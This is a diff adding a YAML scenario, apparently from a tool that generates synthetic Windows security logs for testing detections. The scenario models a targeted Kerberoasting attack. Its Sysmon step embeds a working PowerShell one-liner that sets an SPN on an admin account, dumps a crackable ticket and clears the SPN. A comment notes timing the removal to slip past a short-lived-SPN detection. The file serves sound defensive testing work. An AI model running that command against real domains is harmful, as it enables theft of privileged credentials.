@@ -1,0 +1,36 @@
+name: targeted_kerberoast
+description: Attacker with write access on a user object adds an SPN, requests an RC4 service ticket for it to crack offline, then removes the SPN
+mitre: [T1558.003, T1098]
+severity: high
+weight: 1
+entities:
+  actor: "{{ pick_user(admin=false) }}"
+  source_ws: "{{ actor.workstation or pick_host('workstation') }}"
+  victim: "{{ pick_user(admin=true) }}"
+  dc: "{{ pick_host('domain_controller') }}"
+  spn: "{{ choice(['HTTP', 'MSSQLSvc', 'CIFS', 'host']) }}/{{ stable('spn:' ~ victim.sam, 6, 'abcdefghijklmnopqrstuvwxyz') }}.{{ inv.domain }}"
+  op_add: "{{ guid() }}"
+  op_del: "{{ guid() }}"
+  lid: "{{ logon_id() }}"
+steps:
+  - source: windows_sysmon
+    template: process_create_1
+    vars: {computer: "{{ source_ws }}", user: "{{ actor }}", image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', cmd: 'powershell.exe -nop -c "Set-DomainObject -Identity {{ victim.sam }} -Set @{serviceprincipalname=''{{ spn }}''}; Get-DomainSPNTicket -SPN ''{{ spn }}'' -OutputFormat Hashcat | Out-File $env:TEMP\h.txt; Set-DomainObject -Identity {{ victim.sam }} -Clear serviceprincipalname"', parent_image: 'C:\Windows\explorer.exe', desc: Windows PowerShell, product: "Microsoft® Windows® Operating System", company: Microsoft Corporation, orig: PowerShell.EXE}
+  - source: windows_security
+    template: ds_change_5136
+    vars: {kind: spn_add, dc: "{{ dc }}", actor: "{{ actor }}", target: "{{ victim }}", spn: "{{ spn }}", op_id: "{{ op_add }}", lid: "{{ lid }}"}
+  - source: windows_security
+    template: user_changed_4738
+    vars: {kind: spn, dc: "{{ dc }}", actor: "{{ actor }}", target: "{{ victim }}", lid: "{{ lid }}"}
+  - sleep: {min: 2, max: 8}
+  - source: windows_security
+    template: kerberos_tgs_4769
+    vars: {user: "{{ actor }}", dc: "{{ dc }}", src_host: "{{ source_ws }}", service: "{{ victim.sam }}", service_sid: "{{ victim.sid }}", enc: "0x17", ticket_options: "0x40810000"}
+  - sleep: {min: 5, max: 60}
+  # removed within the 5-minute window of ESCU's short-lived SPN detection
+  - source: windows_security
+    template: ds_change_5136
+    vars: {kind: spn_remove, dc: "{{ dc }}", actor: "{{ actor }}", target: "{{ victim }}", spn: "{{ spn }}", op_id: "{{ op_del }}", lid: "{{ lid }}"}
+  - source: windows_security
+    template: user_changed_4738
+    vars: {kind: spn, dc: "{{ dc }}", actor: "{{ actor }}", target: "{{ victim }}", lid: "{{ lid }}"}
